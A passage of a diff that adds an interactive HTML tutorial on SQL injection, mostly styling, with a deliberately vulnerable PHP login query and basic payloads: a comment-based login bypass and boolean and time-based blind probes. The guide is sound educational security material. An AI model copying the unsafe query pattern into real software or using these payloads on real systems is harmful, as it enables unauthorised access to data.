@@ -1,0 +1,2373 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Mastering SQL Injection (SQLi) — Interactive Guide</title>
+  <script src="https://cdn.tailwindcss.com"></script>
+  <link rel="preconnect" href="https://fonts.googleapis.com">
+  <link href="https://fonts.googleapis.com/css2?family=Inter:wght@300..700&family=JetBrains+Mono:wght@400..700&display=swap" rel="stylesheet">
+  <style>
+    /* ── Base ── */
+    * { scroll-behavior: smooth; }
+    body { font-family: 'Inter', system-ui, sans-serif; }
+    code, pre, .font-mono { font-family: 'JetBrains Mono', monospace !important; }
+
+    /* ── Hero animated grid ── */
+    .hero-grid {
+      background-image:
+        linear-gradient(rgba(6,182,212,.06) 1px, transparent 1px),
+        linear-gradient(90deg, rgba(6,182,212,.06) 1px, transparent 1px);
+      background-size: 60px 60px;
+      animation: grid-drift 20s linear infinite;
+    }
+    @keyframes grid-drift {
+      0%   { background-position: 0 0; }
+      100% { background-position: 60px 60px; }
+    }
+
+    /* ── Glow accent ── */
+    .glow-green { box-shadow: 0 0 25px -5px rgba(34,197,94,.35); }
+    .glow-cyan  { box-shadow: 0 0 25px -5px rgba(6,182,212,.35); }
+    .glow-border-green { border-color: #22c55e; box-shadow: inset 0 0 30px -10px rgba(34,197,94,.15); }
+    .text-neon { text-shadow: 0 0 20px rgba(34,197,94,.5); }
+
+    /* ── Code blocks ── */
+    .code-block {
+      background: #0b1120;
+      border: 1px solid #1e293b;
+      border-radius: .75rem;
+      padding: 1rem 1.25rem;
+      font-size: .85rem;
+      line-height: 1.65;
+      direction: ltr;
+      text-align: left;
+      overflow-x: auto;
+    }
+    .code-block .hl { color: #22c55e; font-weight: 600; }
+    .code-block .cm { color: #64748b; font-style: italic; }
+    .code-block .kw { color: #06b6d4; }
+    .code-block .str { color: #e2e8f0; }
+    .code-block .var { color: #f59e0b; }
+
+    .copy-btn {
+      position: absolute;
+      top: .5rem; right: .5rem;
+      background: #1e293b;
+      border: 1px solid #334155;
+      color: #94a3b8;
+      padding: .25rem .6rem;
+      border-radius: .4rem;
+      font-size: .7rem;
+      cursor: pointer;
+      transition: .2s;
+      font-family: 'Inter', sans-serif;
+    }
+    .copy-btn:hover { background: #334155; color: #e2e8f0; }
+
+    /* ── Playground ── */
+    .tab-btn {
+      padding: .5rem 1.25rem;
+      border-radius: .5rem .5rem 0 0;
+      font-size: .8rem;
+      font-weight: 600;
+      cursor: pointer;
+      transition: .2s;
+      border: 1px solid transparent;
+      border-bottom: none;
+    }
+    .tab-btn.active {
+      background: #0b1120;
+      border-color: #1e293b;
+      color: #22c55e;
+    }
+    .tab-btn:not(.active) {
+      background: transparent;
+      color: #64748b;
+    }
+    .tab-btn:not(.active):hover { color: #94a3b8; }
+
+    /* ── Section transitions ── */
+    .fade-in {
+      opacity: 0;
+      transform: translateY(30px);
+      transition: opacity .7s ease, transform .7s ease;
+    }
+    .fade-in.visible {
+      opacity: 1;
+      transform: translateY(0);
+    }
+
+    /* ── Back to top ── */
+    #backToTop {
+      position: fixed;
+      bottom: 2rem; left: 2rem;
+      z-index: 50;
+      width: 2.75rem; height: 2.75rem;
+      border-radius: 999px;
+      background: #22c55e;
+      color: #0f172a;
+      border: none;
+      font-size: 1.25rem;
+      cursor: pointer;
+      opacity: 0;
+      transform: scale(.7);
+      transition: .25s;
+      box-shadow: 0 0 20px rgba(34,197,94,.3);
+    }
+    #backToTop.show { opacity: 1; transform: scale(1); }
+    #backToTop:hover { background: #16a34a; transform: scale(1.08); }
+
+    /* ── Step connector ── */
+    .step-connector {
+      flex: 1;
+      height: 2px;
+      background: linear-gradient(90deg, #22c55e, #06b6d4);
+      margin: 2rem .5rem 0;
+    }
+    @media (max-width: 768px) { .step-connector { display: none; } }
+
+    /* ── Misc ── */
+    .card-icon {
+      width: 3rem; height: 3rem;
+      border-radius: .75rem;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      font-size: 1.4rem;
+    }
+    .grid-line {
+      background: repeating-linear-gradient(90deg, transparent, transparent 1px, #1e293b 1px, #1e293b 2px);
+    }
+
+    /* ── Divider ── */
+    .divider-advanced {
+      display: flex; align-items: center; gap: 1rem;
+      max-width: 32rem; margin: 0 auto;
+    }
+    .divider-advanced::before,
+    .divider-advanced::after {
+      content: ''; flex: 1; height: 1px;
+      background: linear-gradient(90deg, transparent, #22c55e, transparent);
+    }
+
+    /* ── IAST Architecture Diagram ── */
+    .arch-box {
+      background: #0b1120;
+      border: 1px solid #1e293b;
+      border-radius: .75rem;
+      padding: 1.25rem 1.5rem;
+      text-align: center;
+      min-width: 130px;
+      position: relative;
+      transition: .3s;
+    }
+    .arch-arrow {
+      flex-shrink: 0;
+      color: #22c55e;
+      font-size: 1.4rem;
+      padding: 0 .25rem;
+    }
+    .arch-agent-badge {
+      display: inline-block;
+      background: #22c55e;
+      color: #0f172a;
+      font-size: .6rem;
+      font-weight: 700;
+      padding: .15rem .6rem;
+      border-radius: 999px;
+      letter-spacing: .05em;
+      animation: pulse-badge 2s ease-in-out infinite;
+    }
+    @keyframes pulse-badge {
+      0%, 100% { box-shadow: 0 0 6px rgba(34,197,94,.4); }
+      50%      { box-shadow: 0 0 18px rgba(34,197,94,.7); }
+    }
+
+    /* ── Timeline ── */
+    .timeline-wrap {
+      display: flex;
+      flex-direction: column;
+      gap: 1rem;
+      position: relative;
+    }
+    .timeline-step {
+      display: flex;
+      gap: 1rem;
+      align-items: flex-start;
+      position: relative;
+    }
+    .timeline-step:not(:last-child)::after {
+      content: '';
+      position: absolute;
+      right: 1.1rem; top: 2.25rem;
+      width: 2px; height: calc(100% + .5rem);
+      background: linear-gradient(180deg, #22c55e, #06b6d4, transparent);
+    }
+    .timeline-dot {
+      width: 2.5rem; height: 2.5rem;
+      border-radius: 999px;
+      flex-shrink: 0;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      font-weight: 700;
+      font-size: .85rem;
+      z-index: 1;
+    }
+    .timeline-body {
+      flex: 1;
+      background: #0b1120;
+      border: 1px solid #1e293b;
+      border-radius: .75rem;
+      padding: .9rem 1.1rem;
+    }
+
+    /* ── Expandable cards ── */
+    .expand-card {
+      background: #0b1120;
+      border: 1px solid #1e293b;
+      border-radius: 1rem;
+      padding: 1.25rem;
+      transition: .3s;
+      cursor: pointer;
+    }
+    .expand-card:hover { border-color: #334155; }
+    .expand-trigger {
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      gap: .75rem;
+      cursor: pointer;
+      user-select: none;
+    }
+    .expand-icon {
+      flex-shrink: 0;
+      width: 1.6rem; height: 1.6rem;
+      border-radius: 999px;
+      background: #1e293b;
+      color: #94a3b8;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      font-size: .85rem;
+      transition: transform .3s;
+    }
+    .expand-card.open .expand-icon { transform: rotate(180deg); }
+    .expand-body {
+      display: grid;
+      grid-template-rows: 0fr;
+      transition: grid-template-rows .4s ease;
+    }
+    .expand-card.open .expand-body { grid-template-rows: 1fr; }
+    .expand-body > div { overflow: hidden; }
+
+    /* ── AST comparison ── */
+    .ast-box {
+      background: #0b1120;
+      border: 1px solid #1e293b;
+      border-radius: 1rem;
+      padding: 1.25rem;
+      min-height: 160px;
+    }
+    .ast-box .node {
+      display: inline-block;
+      padding: .15rem .5rem;
+      border-radius: .3rem;
+      font-size: .75rem;
+      margin: .15rem 0;
+    }
+
+    /* ── Symbolic Execution Tree ── */
+    .sym-tree {
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+      gap: .75rem;
+      font-family: 'JetBrains Mono', monospace;
+    }
+    .sym-tree .level {
+      display: flex;
+      justify-content: center;
+      gap: 2rem;
+      width: 100%;
+      position: relative;
+    }
+    .sym-node {
+      background: #0b1120;
+      border: 1px solid #1e293b;
+      border-radius: .65rem;
+      padding: .45rem .9rem;
+      font-size: .8rem;
+      text-align: center;
+      min-width: 70px;
+      transition: .3s;
+      position: relative;
+    }
+    .sym-node.alpha {
+      border-color: #22c55e;
+      background: #22c55e/5;
+      box-shadow: 0 0 16px -4px rgba(34,197,94,.25);
+    }
+    .sym-node.smt {
+      border-color: #06b6d4;
+      background: linear-gradient(135deg, #0b1120, #0f1a30);
+      box-shadow: 0 0 24px -4px rgba(6,182,212,.35);
+    }
+    .sym-node .math {
+      color: #22c55e;
+      font-size: 1rem;
+      font-weight: 700;
+    }
+    .sym-branch {
+      width: 100%;
+      height: 0;
+      border-top: 1px dashed #334155;
+      position: absolute;
+      top: 50%;
+    }
+    .sym-join {
+      width: 2px;
+      height: 1rem;
+      background: #334155;
+    }
+    .sym-label {
+      font-size: .6rem;
+      color: #64748b;
+      margin-top: .15rem;
+    }
+
+    /* ── Fuzzing feedback loop ── */
+    .fuzz-step {
+      display: flex; gap: 1rem; align-items: flex-start;
+      position: relative;
+    }
+    .fuzz-step:not(:last-child)::after {
+      content: ''; position: absolute;
+      right: 1.35rem; top: 2.5rem;
+      width: 2px; height: calc(100% + .5rem);
+      background: linear-gradient(180deg, #22c55e, #06b6d4, transparent);
+    }
+    .fuzz-num {
+      width: 2.75rem; height: 2.75rem;
+      border-radius: 999px; flex-shrink: 0;
+      display: flex; align-items: center; justify-content: center;
+      font-weight: 700; font-size: .9rem;
+      z-index: 1;
+    }
+    .fuzz-body {
+      flex: 1; background: #0b1120;
+      border: 1px solid #1e293b; border-radius: .75rem;
+      padding: .9rem 1.1rem;
+    }
+    .tech-badge {
+      display: inline-block;
+      background: #1e293b; border: 1px solid #334155;
+      border-radius: 999px; padding: .15rem .6rem;
+      font-size: .65rem; font-weight: 600;
+      color: #06b6d4;
+    }
+    .cov-bar {
+      height: 1.2rem; border-radius: 999px;
+      background: #1e293b; overflow: hidden;
+      position: relative;
+    }
+    .cov-fill {
+      height: 100%; border-radius: 999px;
+      transition: width .6s;
+      display: flex; align-items: center;
+      padding-left: .5rem;
+      font-size: .6rem; font-weight: 700; color: #0f172a;
+    }
+
+    /* ── GNN Pipeline ── */
+    .pipe-box {
+      background: #0b1120;
+      border: 1px solid #1e293b;
+      border-radius: 1rem;
+      padding: 1.25rem;
+      text-align: center;
+      flex: 1;
+      min-width: 0;
+      transition: .3s;
+    }
+    .pipe-box:hover { border-color: #22c55e; transform: translateY(-2px); }
+    .pipe-arrow {
+      flex-shrink: 0;
+      color: #22c55e; font-size: 1.5rem;
+      padding: .5rem .25rem 0;
+    }
+    .pill-tag {
+      display: inline-block;
+      background: #1e293b; border: 1px solid #334155;
+      border-radius: 999px; padding: .1rem .55rem;
+      font-size: .6rem; font-weight: 600; color: #22c55e;
+    }
+
+    /* ── Memory Taint View ── */
+    .mem-row {
+      display: flex; flex-wrap: wrap; gap: .5rem;
+      justify-content: center;
+    }
+    .mem-block {
+      background: #0b1120;
+      border: 1px solid #1e293b;
+      border-radius: .5rem;
+      padding: .5rem .65rem;
+      min-width: 80px;
+      text-align: center;
+      font-size: .65rem;
+      position: relative;
+      transition: .3s;
+    }
+    .mem-block .addr {
+      display: block;
+      color: #475569;
+      font-family: 'JetBrains Mono', monospace;
+      font-size: .55rem;
+    }
+    .mem-block .label {
+      display: block;
+      color: #94a3b8;
+      font-weight: 600;
+      margin-top: .15rem;
+    }
+    .mem-block.taint-highlight {
+      border-color: #22c55e;
+      box-shadow: 0 0 20px -4px rgba(34,197,94,.3);
+    }
+    .mem-block.taint-alert {
+      border-color: #ef4444;
+      box-shadow: 0 0 24px -4px rgba(239,68,68,.35);
+      animation: pulse-alert 1.5s ease-in-out infinite;
+    }
+    @keyframes pulse-alert {
+      0%, 100% { box-shadow: 0 0 12px -4px rgba(239,68,68,.3); }
+      50%      { box-shadow: 0 0 28px -4px rgba(239,68,68,.6); }
+    }
+    .taint-bit {
+      display: inline-block;
+      background: #22c55e; color: #0f172a;
+      border-radius: 999px;
+      padding: .1rem .45rem;
+      font-size: .55rem; font-weight: 700;
+      letter-spacing: .05em;
+      animation: pulse-badge 2s ease-in-out infinite;
+    }
+    .taint-track {
+      display: flex; align-items: center; gap: .15rem;
+      flex-wrap: wrap; justify-content: center;
+      position: relative;
+    }
+    .taint-arrow {
+      color: #22c55e; font-size: .8rem;
+      opacity: .6;
+    }
+    .sanitization-block {
+      border-color: #f59e0b;
+      background: #78350f20;
+    }
+    .sanitization-block .label { color: #f59e0b; }
+
+    /* ── Simulation Lab ── */
+    .sim-lab {
+      background: #0a0a0a;
+      border: 1px solid #1a1a1a;
+      border-radius: 1rem;
+      font-family: 'JetBrains Mono', monospace;
+    }
+    .sim-lab .terminal-header {
+      background: #111;
+      border-bottom: 1px solid #1a1a1a;
+      padding: .5rem 1rem;
+      border-radius: 1rem 1rem 0 0;
+      display: flex;
+      align-items: center;
+      gap: .5rem;
+    }
+    .sim-lab .dot { width: 10px; height: 10px; border-radius: 50%; }
+    .sim-lab .dot.red { background: #ef4444; }
+    .sim-lab .dot.yellow { background: #eab308; }
+    .sim-lab .dot.green { background: #22c55e; }
+    .sim-lab .input-field {
+      background: #0f0f0f;
+      border: 1px solid #1a1a1a;
+      border-radius: .5rem;
+      padding: .55rem .75rem;
+      color: #22c55e;
+      font-family: 'JetBrains Mono', monospace;
+      font-size: .85rem;
+      width: 100%;
+      outline: none;
+      transition: border-color .25s;
+    }
+    .sim-lab .input-field:focus { border-color: #22c55e; }
+    .sim-lab .input-field::placeholder { color: #334155; }
+    .sim-lab .btn-green {
+      background: #22c55e; color: #0a0a0a;
+      font-weight: 700; font-size: .75rem;
+      padding: .55rem 1.25rem;
+      border-radius: .5rem;
+      border: none;
+      cursor: pointer;
+      transition: .2s;
+      font-family: 'JetBrains Mono', monospace;
+    }
+    .sim-lab .btn-green:hover { background: #16a34a; }
+    .sim-lab .visualizer {
+      background: #050505;
+      border: 1px solid #1a1a1a;
+      border-radius: .5rem;
+      padding: .75rem 1rem;
+      font-size: .78rem;
+      line-height: 1.6;
+      min-height: 4rem;
+      direction: ltr;
+      text-align: left;
+      overflow-x: auto;
+    }
+    .sim-lab .visualizer .keyword { color: #06b6d4; }
+    .sim-lab .visualizer .string { color: #e2e8f0; }
+    .sim-lab .visualizer .inject { color: #22c55e; font-weight: 700; }
+    .sim-lab .visualizer .error { color: #ef4444; }
+    .sim-lab .visualizer .comment { color: #64748b; font-style: italic; }
+    .sim-lab .result-banner {
+      padding: .75rem 1rem;
+      border-radius: .5rem;
+      font-weight: 700;
+      font-size: .8rem;
+      text-align: center;
+      transition: all .4s ease;
+    }
+    .sim-lab .result-banner.granted {
+      background: #22c55e20;
+      border: 1px solid #22c55e;
+      color: #22c55e;
+      transform: scale(1);
+    }
+    .sim-lab .result-banner.denied {
+      background: #ef444420;
+      border: 1px solid #ef4444;
+      color: #ef4444;
+    }
+    .sim-lab .result-banner.confirmed {
+      background: #06b6d420;
+      border: 1px solid #06b6d4;
+      color: #06b6d4;
+      animation: slide-in .5s ease;
+    }
+    .sim-lab .product-box {
+      background: #0f0f0f;
+      border: 1px solid #1a1a1a;
+      border-radius: .5rem;
+      padding: .75rem 1rem;
+      text-align: center;
+      min-height: 3.5rem;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      font-size: .85rem;
+      transition: .3s;
+    }
+    .sim-lab .badge-slide {
+      max-height: 0;
+      overflow: hidden;
+      transition: max-height .5s ease, opacity .4s ease;
+      opacity: 0;
+    }
+    .sim-lab .badge-slide.open {
+      max-height: 200px;
+      opacity: 1;
+    }
+    @keyframes slide-in {
+      0% { transform: translateY(-10px); opacity: 0; }
+      100% { transform: translateY(0); opacity: 1; }
+    }
+    .sim-lab .divider-lab {
+      width: 100%; height: 1px;
+      background: linear-gradient(90deg, transparent, #22c55e, transparent);
+      margin: 1rem 0;
+    }
+
+    /* ── AI Scanner Simulator ── */
+    .ai-scan {
+      background: #0a0a0a;
+      border: 1px solid #1a1a1a;
+      border-radius: 1rem;
+      font-family: 'JetBrains Mono', monospace;
+    }
+    .ai-scan .scan-header {
+      background: #111;
+      border-bottom: 1px solid #1a1a1a;
+      padding: .6rem 1rem;
+      border-radius: 1rem 1rem 0 0;
+      display: flex; align-items: center; gap: .5rem;
+    }
+    .ai-scan .scan-bar-wrap {
+      background: #090909;
+      border: 1px solid #1a1a1a;
+      border-radius: .75rem;
+      padding: .65rem .75rem;
+      display: flex; gap: .5rem;
+      align-items: center;
+    }
+    .ai-scan .scan-input {
+      flex: 1;
+      background: transparent;
+      border: none;
+      color: #22c55e;
+      font-family: 'JetBrains Mono', monospace;
+      font-size: .8rem;
+      outline: none;
+    }
+    .ai-scan .scan-input::placeholder { color: #2a2a2a; }
+    .ai-scan .scan-btn {
+      background: #22c55e; color: #0a0a0a;
+      font-weight: 700; font-size: .7rem;
+      padding: .5rem 1.1rem;
+      border-radius: .5rem;
+      border: none;
+      cursor: pointer;
+      transition: .2s;
+      font-family: 'JetBrains Mono', monospace;
+      white-space: nowrap;
+    }
+    .ai-scan .scan-btn:hover { background: #16a34a; }
+    .ai-scan .scan-btn:disabled { opacity: .4; cursor: not-allowed; }
+    .ai-scan .report-step {
+      opacity: 0;
+      transform: translateY(12px);
+      transition: opacity .5s ease, transform .5s ease;
+    }
+    .ai-scan .report-step.visible {
+      opacity: 1;
+      transform: translateY(0);
+    }
+    .ai-scan .log-line {
+      padding: .35rem 0;
+      border-bottom: 1px solid #0f0f0f;
+      font-size: .72rem;
+      direction: ltr;
+      text-align: left;
+    }
+    .ai-scan .log-line:last-child { border-bottom: none; }
+    .ai-scan .log-line .ts { color: #475569; }
+    .ai-scan .log-line .arrow { color: #22c55e; }
+    .ai-scan .log-line .check { color: #06b6d4; }
+    .ai-scan .phase-tag {
+      display: inline-block;
+      padding: .1rem .55rem;
+      border-radius: 999px;
+      font-size: .55rem;
+      font-weight: 700;
+      letter-spacing: .05em;
+    }
+    .ai-scan .typewriter {
+      overflow: hidden;
+      white-space: pre-wrap;
+      animation: typewrite .8s steps(60) forwards;
+    }
+    @keyframes typewrite {
+      from { max-width: 0; }
+      to { max-width: 100%; }
+    }
+    .ai-scan .verdict-box {
+      border-radius: .75rem;
+      padding: 1rem 1.25rem;
+      font-size: .78rem;
+      line-height: 1.6;
+    }
+  </style>
+</head>
+<body class="bg-[#0f172a] text-slate-200 antialiased">
+
+  <!-- ════════════════════ NAVBAR ════════════════════ -->
+  <nav class="sticky top-0 z-40 bg-[#0f172a]/80 backdrop-blur-md border-b border-slate-800">
+    <div class="max-w-6xl mx-auto px-4 h-14 flex items-center justify-between">
+      <span class="text-sm font-bold tracking-tight">
+        <span class="text-[#22c55e]">&lt;</span>
+        <span class="text-white">SQLi</span>
+        <span class="text-[#06b6d4]">_Mastery</span>
+        <span class="text-[#22c55e]">/&gt;</span>
+      </span>
+      <div class="hidden md:flex items-center gap-5 text-xs text-slate-400">
+        <a href="#mechanism" class="hover:text-[#06b6d4] transition">Mechanism</a>
+        <a href="#types" class="hover:text-[#06b6d4] transition">Types</a>
+        <a href="#detection" class="hover:text-[#06b6d4] transition">Detection</a>
+        <a href="#solution" class="hover:text-[#06b6d4] transition">Solution</a>
+        <span class="text-slate-700">|</span>
+        <a href="#iast" class="text-[#22c55e] hover:text-white transition font-semibold">IAST</a>
+        <a href="#second-order" class="text-[#22c55e] hover:text-white transition font-semibold">2nd-Order</a>
+        <a href="#frameworks" class="text-[#22c55e] hover:text-white transition font-semibold">Frameworks</a>
+        <a href="#ast" class="text-[#22c55e] hover:text-white transition font-semibold">AST</a>
+        <span class="text-slate-700">|</span>
+        <a href="#symbolic" class="text-[#06b6d4] hover:text-white transition font-semibold">Symbolic</a>
+        <a href="#fuzzing" class="text-[#06b6d4] hover:text-white transition font-semibold">Fuzzing</a>
+        <a href="#gnn" class="text-[#06b6d4] hover:text-white transition font-semibold">GNN</a>
+        <a href="#taint" class="text-[#06b6d4] hover:text-white transition font-semibold">Taint</a>
+      </div>
+    </div>
+  </nav>
+
+  <!-- ════════════════════ SECTION 1 — HERO ════════════════════ -->
+  <section class="hero-grid relative overflow-hidden min-h-[90vh] flex items-center justify-center px-4">
+    <div class="absolute inset-0 bg-gradient-to-b from-[#0f172a]/30 via-transparent to-[#0f172a]/80 pointer-events-none"></div>
+    <div class="relative z-10 text-center max-w-3xl">
+      <span class="inline-block text-xs font-bold tracking-[.25em] uppercase text-[#06b6d4] mb-4">Cybersecurity Deep Dive</span>
+      <h1 class="text-4xl md:text-6xl font-bold leading-tight text-white">
+        Mastering
+        <span class="text-[#22c55e] text-neon">SQL Injection</span>
+        <span class="block text-2xl md:text-3xl font-light text-slate-400 mt-3">(SQLi)</span>
+      </h1>
+      <p class="mt-6 text-base md:text-lg text-slate-400 leading-relaxed max-w-2xl mx-auto">
+        Understanding how databases interpret <em class="text-[#22c55e] not-italic">code</em> versus
+        <em class="text-[#06b6d4] not-italic">data</em>, the many shapes a vulnerability can take,
+        and the diagnostic techniques used to uncover them.
+      </p>
+      <div class="mt-10 flex flex-wrap justify-center gap-4">
+        <a href="#mechanism" class="inline-flex items-center gap-2 bg-[#22c55e] text-[#0f172a] font-semibold px-6 py-3 rounded-xl text-sm hover:bg-[#16a34a] transition shadow-lg shadow-[#22c55e]/20">
+          Start Learning &darr;
+        </a>
+        <a href="#solution" class="inline-flex items-center gap-2 border border-slate-600 text-slate-300 font-semibold px-6 py-3 rounded-xl text-sm hover:border-[#06b6d4] hover:text-[#06b6d4] transition">
+          Skip to The Fix
+        </a>
+      </div>
+    </div>
+  </section>
+
+  <!-- ════════════════════ SECTION 2 — CORE MECHANISM ════════════════════ -->
+  <section id="mechanism" class="max-w-6xl mx-auto px-4 py-20 md:py-28 fade-in">
+    <div class="text-center mb-14">
+      <span class="text-xs font-bold tracking-[.2em] uppercase text-[#06b6d4]">Section 02</span>
+      <h2 class="text-3xl md:text-4xl font-bold text-white mt-2">The Core Mechanism</h2>
+      <p class="text-slate-400 mt-2 max-w-xl mx-auto">Failing to separate user data from SQL commands is the root of all SQLi.</p>
+    </div>
+
+    <div class="grid md:grid-cols-2 gap-8 items-start">
+
+      <!-- Left — Explanation -->
+      <div class="bg-slate-800/40 border border-slate-700/60 rounded-2xl p-6 md:p-8">
+        <h3 class="text-lg font-bold text-white flex items-center gap-2">
+          <span class="w-6 h-6 rounded bg-red-500/20 flex items-center justify-center text-red-400 text-xs font-bold">!</span>
+          The Vulnerability
+        </h3>
+        <p class="text-sm text-slate-400 mt-4 leading-relaxed">
+          When a developer embeds user-supplied data directly into an SQL query string without
+          sanitisation or parameterisation, an attacker can <em class="text-[#22c55e] not-italic">break out</em>
+          of the intended data context and inject SQL keywords or operators.
+        </p>
+        <p class="text-sm text-slate-400 mt-3 leading-relaxed">
+          The database server cannot distinguish between the query <strong class="text-white">code</strong>
+          and the attacker's <strong class="text-white">data</strong> — it executes both, giving the attacker
+          full control over the query logic, authentication bypass, data exfiltration, and even
+          remote command execution on the server.
+        </p>
+        <div class="mt-6 bg-red-900/20 border border-red-800/40 rounded-xl p-4">
+          <p class="text-xs text-red-400 font-semibold">&#9654; Root Cause</p>
+          <p class="text-sm text-red-300 mt-1">Lack of separation between SQL code and user-supplied data — also known as <strong>dynamic query construction</strong>.</p>
+        </div>
+      </div>
+
+      <!-- Right — Interactive Playground -->
+      <div>
+        <!-- PHP code block -->
+        <div class="relative">
+          <div class="code-block text-sm">
+            <span class="text-slate-500">&lt;?php</span><br>
+            <span class="text-slate-500">// Unsafe login query — DO NOT USE</span><br>
+            <span class="var">$username</span> = <span class="str">$_POST[</span><span class="str">'username'</span><span class="str">]</span>;<br>
+            <span class="var">$password</span> = <span class="str">$_POST[</span><span class="str">'password'</span><span class="str">]</span>;<br><br>
+            <span class="var">$sql</span> = <span class="str">"SELECT * FROM users</span><br>
+            <span class="str">&nbsp;&nbsp;&nbsp;&nbsp;&nbsp;&nbsp;&nbsp;&nbsp;&nbsp;&nbsp;WHERE username = '<span class="hl">$username</span>'</span><br>
+            <span class="str">&nbsp;&nbsp;&nbsp;&nbsp;&nbsp;&nbsp;&nbsp;&nbsp;&nbsp;&nbsp;AND password = '<span class="hl">$password</span>'"</span>;<br><br>
+            <span class="kw">$db</span>-&gt;<span class="kw">query</span>(<span class="var">$sql</span>); <span class="cm">// &#9888; vulnerable</span>
+          </div>
+          <button class="copy-btn" data-copy="code-mechanism">&#128203; Copy</button>
+        </div>
+
+        <!-- Tabs -->
+        <div class="flex mt-4">
+          <button class="tab-btn active" data-tab="normal">Normal Input</button>
+          <button class="tab-btn" data-tab="malicious">Malicious Payload</button>
+        </div>
+
+        <!-- Tab content -->
+        <div id="tab-normal" class="code-block rounded-t-none border-t-0 !pt-4" role="region">
+          <span class="text-slate-500">-- Normal user authentication</span><br>
+          <span class="kw">SELECT</span> * <span class="kw">FROM</span> users<br>
+          <span class="kw">WHERE</span> username = <span class="str">'john_doe'</span><br>
+          <span class="kw">AND</span> password = <span class="str">'password123'</span>
+        </div>
+        <div id="tab-malicious" class="code-block rounded-t-none border-t-0 !pt-4 hidden" role="region">
+          <span class="text-slate-500">-- Malicious input exploits the query structure</span><br>
+          <span class="kw">SELECT</span> * <span class="kw">FROM</span> users<br>
+          <span class="kw">WHERE</span> username = <span class="str">'admin'</span> <span class="hl">--' AND password = ''</span><br><br>
+          <span class="cm">/* The <span class="hl">--</span> comments out the password check.<br>
+             &nbsp;&nbsp; The attacker logs in as 'admin' without knowing the password. */</span>
+        </div>
+      </div>
+    </div>
+  </section>
+
+  <!-- ════════════════════ SECTION 3 — TYPES OF SQLi ════════════════════ -->
+  <section id="types" class="bg-slate-900/60 border-y border-slate-800 py-20 md:py-28 fade-in">
+    <div class="max-w-6xl mx-auto px-4">
+      <div class="text-center mb-14">
+        <span class="text-xs font-bold tracking-[.2em] uppercase text-[#06b6d4]">Section 03</span>
+        <h2 class="text-3xl md:text-4xl font-bold text-white mt-2">The Main Types of SQLi</h2>
+        <p class="text-slate-400 mt-2 max-w-xl mx-auto">SQL injection manifests in three broad categories, each with unique detection vectors.</p>
+      </div>
+
+      <div class="grid md:grid-cols-3 gap-6">
+
+        <!-- Card A – In-Band -->
+        <div class="bg-[#0f172a] border border-slate-700/60 rounded-2xl p-6 glow-cyan hover:-translate-y-1 transition-transform duration-300">
+          <div class="card-icon bg-cyan-500/10 text-[#06b6d4] mb-4">
+            <svg class="w-6 h-6" fill="none" stroke="currentColor" stroke-width="2" viewBox="0 0 24 24"><path d="M8 9l3 3-3 3m5 0h3M5 20h14a2 2 0 002-2V6a2 2 0 00-2-2H5a2 2 0 00-2 2v12a2 2 0 002 2z"/></svg>
+          </div>
+          <h3 class="text-lg font-bold text-white">In-Band SQLi <span class="text-xs text-slate-500 font-normal">(Classic)</span></h3>
+          <p class="text-sm text-slate-400 mt-2 leading-relaxed">The attacker uses the <strong class="text-white">same channel</strong> to inject the payload and retrieve results. Most common and easiest to exploit.</p>
+          <hr class="border-slate-700 my-4">
+          <div class="space-y-3 text-sm">
+            <div>
+              <span class="text-[#06b6d4] font-bold">Error-Based</span>
+              <p class="text-slate-400 text-xs mt-0.5">Forces the database to emit error messages that reveal schema, table names, or column data.</p>
+            </div>
+            <div>
+              <span class="text-[#06b6d4] font-bold">UNION-Based</span>
+              <p class="text-slate-400 text-xs mt-0.5">Appends a <code class="text-[#22c55e]">UNION SELECT</code> to graft attacker-controlled rows onto the legitimate result set.</p>
+            </div>
+          </div>
+        </div>
+
+        <!-- Card B – Inferential (Blind) -->
+        <div class="bg-[#0f172a] border border-slate-700/60 rounded-2xl p-6 glow-green hover:-translate-y-1 transition-transform duration-300">
+          <div class="card-icon bg-green-500/10 text-[#22c55e] mb-4">
+            <svg class="w-6 h-6" fill="none" stroke="currentColor" stroke-width="2" viewBox="0 0 24 24"><path d="M15 12a3 3 0 11-6 0 3 3 0 016 0z"/><path d="M2.458 12C3.732 7.943 7.523 5 12 5c4.478 0 8.268 2.943 9.542 7-1.274 4.057-5.064 7-9.542 7-4.477 0-8.268-2.943-9.542-7z"/></svg>
+          </div>
+          <h3 class="text-lg font-bold text-white">Inferential SQLi <span class="text-xs text-slate-500 font-normal">(Blind)</span></h3>
+          <p class="text-sm text-slate-400 mt-2 leading-relaxed">No error messages or data are returned. The attacker infers truth by observing <strong class="text-white">behavioural differences</strong> in the application response.</p>
+          <hr class="border-slate-700 my-4">
+          <div class="space-y-3 text-sm">
+            <div>
+              <span class="text-[#22c55e] font-bold">Boolean-Based</span>
+              <p class="text-slate-400 text-xs mt-0.5">Sends <code class="text-white">AND 1=1</code> vs <code class="text-white">AND 1=2</code>. Different page content reveals the truth value of each condition.</p>
+            </div>
+            <div>
+              <span class="text-[#22c55e] font-bold">Time-Based</span>
+              <p class="text-slate-400 text-xs mt-0.5">Uses <code class="text-white">SLEEP(10)</code> (MySQL) or <code class="text-white">WAITFOR DELAY '0:0:10'</code> (MSSQL). A delayed response = condition is true.</p>
+            </div>
+          </div>
+        </div>
+
+        <!-- Card C – Out-of-Band -->
+        <div class="bg-[#0f172a] border border-slate-700/60 rounded-2xl p-6 glow-cyan hover:-translate-y-1 transition-transform duration-300">
+          <div class="card-icon bg-cyan-500/10 text-[#06b6d4] mb-4">
+            <svg class="w-6 h-6" fill="none" stroke="currentColor" stroke-width="2" viewBox="0 0 24 24"><path d="M7 21a4 4 0 01-4-4V5a2 2 0 012-2h4a2 2 0 012 2v12a4 4 0 01-4 4zm0 0h12a2 2 0 002-2v-4a2 2 0 00-2-2h-2.343M11 7.343l1.657-1.657a2 2 0 012.828 0l2.829 2.829a2 2 0 010 2.828l-8.486 8.485M7 17h.01"/></svg>
+          </div>
+          <h3 class="text-lg font-bold text-white">Out-of-Band SQLi <span class="text-xs text-slate-500 font-normal">(OAST)</span></h3>
